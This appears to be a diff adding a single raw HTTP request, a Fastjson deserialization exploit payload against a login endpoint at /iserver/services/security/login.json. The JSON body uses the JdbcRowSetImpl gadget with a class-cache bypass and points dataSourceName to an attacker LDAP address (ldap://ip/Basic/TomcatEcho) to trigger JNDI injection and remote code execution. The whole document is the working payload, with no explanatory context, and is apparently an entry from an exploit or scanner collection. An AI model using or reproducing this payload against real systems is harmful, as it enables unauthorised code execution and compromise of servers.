@@ -1,0 +1,15 @@
+POST /iserver/services/security/login.json HTTP/1.1
+Host: 
+Content-Type: application/json
+
+{
+"rasdnd1": {
+    "@type": "java.lang.Class", 
+    "val": "com.sun.rowset.JdbcRowSetImpl"
+}, 
+"randfd2": {
+    "@type": "com.sun.rowset.JdbcRowSetImpl", 
+    "dataSourceName": "ldap://ip/Basic/TomcatEcho", 
+    "autoCommit": true
+}
+}
